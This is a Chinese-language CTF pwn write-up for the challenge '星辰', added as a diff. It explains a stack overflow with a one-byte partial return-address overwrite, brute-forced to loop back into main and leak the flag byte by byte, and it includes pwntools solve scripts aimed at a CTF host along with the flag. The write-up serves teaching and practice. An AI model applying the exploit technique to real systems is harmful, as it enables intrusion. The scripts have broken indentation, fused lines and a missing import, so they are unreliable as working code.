@@ -1,0 +1,88 @@
+星辰
+方向：pwn
+出题人：Fallsnow
+考察点：栈溢出，逐字节读出
+flag{aab7b925-b6a2-4229-bf5d-f7643c5d9f80}
+解题过程：首先先用IDA打开那个二进制文件，阅读里面的main函数：
+发现 read(0, buf, 0x49)。
+buf 只有 64 字节（0x40），但 read 读了 0x49 = 73 字节，多出来 9 字节会溢出。
+接着算偏移量
+在 IDA 里看到 buf 在 [rbp-40h]，算出偏移 = 64（buf）+ 8（rbp）= 72 字节。
+前 72 字节填满 buf 和 rbp，第 73 字节开始才会覆盖返回地址。
+只溢出 9 字节（73 - 64 = 9），其中 8 字节会覆盖 rbp，真正能改返回地址的只有 1 字节。
+枚举字节
+写了个py程序，把返回地址低字节从 0x00 到 0xFF 逐个试，看哪个值能让程序行为异常。
+因为我不知道改到哪个地址能让程序跳回 main 重新循环，所以只能一个个试了。试到 0x1c、0x1e、0x3e 等值时，程序确实重新打印了欢迎语，说明跳回成功了。
+当时的解题脚本：
+cat > ~/pwn1/solve3.py << 'PYEOF'
+from pwn import *
+context(log_level='error', arch='amd64', os='linux')
+flag = b''
+JUMP_BYTE = b'\x1c'
+p = remote('nc1.ctfplus.cn', 32037)
+for i in range(50):
+    try:
+        p.recvuntil(b'just one byte:\n')
+        ch = p.recvline().strip()
+        print(f"[+] byte {i}: {ch}")
+        flag += ch
+        
+        if ch == b'}' or len(flag) > 40:
+            break
+        
+        p.recvuntil(b'Do you like it?')
+        p.send(b'A' * 72 + JUMP_BYTE)
+print(f"\n[+] 读到的内容: {flag}")
+p.close()
+PYEOF
+cd ~/pwn1 && python solve3.py
+这里的话我使用了枚举法，
+在同一个连接里反复触发跳转，发现每次读到的字符不一样，不过我当时看到读的位数少，说明读的次数不多，但是输出的字符不一样，说明能逐字节读出 flag，这正好就是出题人的题目描述：一个一个观星，然后拼出flag，就是考察了利用栈溢出来逐个字节读出。
+修改了一下，解题脚本：
+cat > ~/pwn1/solve_final.py << 'PYEOF'
+context(log_level=
+'error', arch='amd64', os='linux', timeout=10)
+flag = b''JUMP_BYTE = b'\x1c'
+try:
+p = remote('nc1.ctfplus.cn', 32037)
+except Exception as e:
+log.error(f"连接失败: {e}")
+    exit(0)
+for i in range(100):
+    try:
+        p.recvuntil(b'just one byte:\n')
+        ch = p.recvline().rstrip(b'\n')          
+        print(f"[+] byte {i}: {ch.decode(errors='replace')}")
+        flag += ch
+
+        if ch == b'}':
+            print("[+] 读到结尾")
+            break
+
+        p.recvuntil(b'Do you like it?')
+        p.send(b'A' * 72+ JUMP_BYTE)
+
+    except EOFError:        
+print("[!] 连接结束（EOF），停止读取")
+        break
+    except Exception as e:
+        print(f"[!] 第 {i} 次异常: {e}")
+        continue
+
+p.close()
+
+# 探测是否双花括号：原文已带 flag{ 就直接打印，否则才补壳
+s = flag.decode(errors='replace')
+if s.startswith('flag{'):
+    print(f"\n[+] 完整 flag: {s}")
+else:
+print(f"\n[+] 完整 flag: flag{{{s}}}")
+PYEOF
+cd ~/pwn1 && python solve_final.py
+总结：这其实是pwn最友好的一种吧，但我居然爆肝了三个小时才搞定。
+这个题考察的是栈溢出，做这种题要打开IDA，阅读里面的main函数，看一看读取多少个字节？
+（看到读取的是73字节，然后算偏移量，看看buf和rbp堆了多少个字节，算出来是72个），但是我能操作的空间只有一个字节，所以我就得尝试
+，到底哪一个字节才可以跳回main函数（我了解到，这种题通常开了地址随机化，每一次启动，main函数的地址都是随机的，但是只有1个字节需要我去猜
+，那么我就可以采用暴力枚举的方式，只需要尝试256次，这个大概只需几秒，比算要好）。我只需要尝试哪一个字节可以返回main函数的入口
+(一旦我把这个字节试出来了，就可以一直用，原因是 ASLR 只随机化"页对齐"的基址，最低 12 位是固定的。）触发read循环，读出下一个字节
+，事实证明它每次读的字符都不一样，这说明我这个是可行的。接着就是修改一下脚本，让它读的次数更多，这样就可以完整地读出flag了。
